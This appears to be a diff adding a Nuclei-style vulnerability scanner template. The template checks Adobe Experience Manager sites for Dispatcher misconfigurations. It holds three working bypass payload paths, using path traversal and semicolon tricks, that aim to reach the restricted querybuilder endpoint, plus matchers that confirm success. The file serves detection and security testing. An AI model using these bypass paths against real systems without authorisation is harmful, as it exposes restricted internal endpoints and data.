@@ -1,0 +1,44 @@
+id: aem-dispatcher-bypass
+name: Adobe Experience Manager - Dispatcher Bypass
+author: DhiyaneshDK,assetnote
+severity: medium
+description: Detected potential Adobe Experience Manager (AEM) Dispatcher misconfigurations that could have allowed bypassing request filtering, exposing internal endpoints, or permitting unauthorised access to restricted resources.
+tags:
+- adobe
+- aem
+- dispatcher
+- vuln
+- nuclei
+references:
+- https://docs.google.com/presentation/d/1PypHgd0r3ZVII7e5fLX5JjZIJQfAsMEydLnug0yFb9k/edit#slide=id.g37d60d13275_0_7
+- https://docs.google.com/presentation/d/1PypHgd0r3ZVII7e5fLX5JjZIJQfAsMEydLnug0yFb9k/edit#slide=id.g38aaa0ee08d_0_20
+- https://docs.google.com/presentation/d/1PypHgd0r3ZVII7e5fLX5JjZIJQfAsMEydLnug0yFb9k/edit#slide=id.g37f32161a1b_0_38
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /{{paths}} HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  attack: batteringram
+  payloads:
+    paths:
+    - graphql/execute.json/..%2f../bin/querybuilder.json
+    - bin/querybuilder.json;x='x/.ico/y'
+    - bin/querybuilder.json;x='x/graphql/execute/json/y'
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"success":true'
+    - '"results":'
+    - '"hits":'
+  - type: status
+    status:
+    - 200
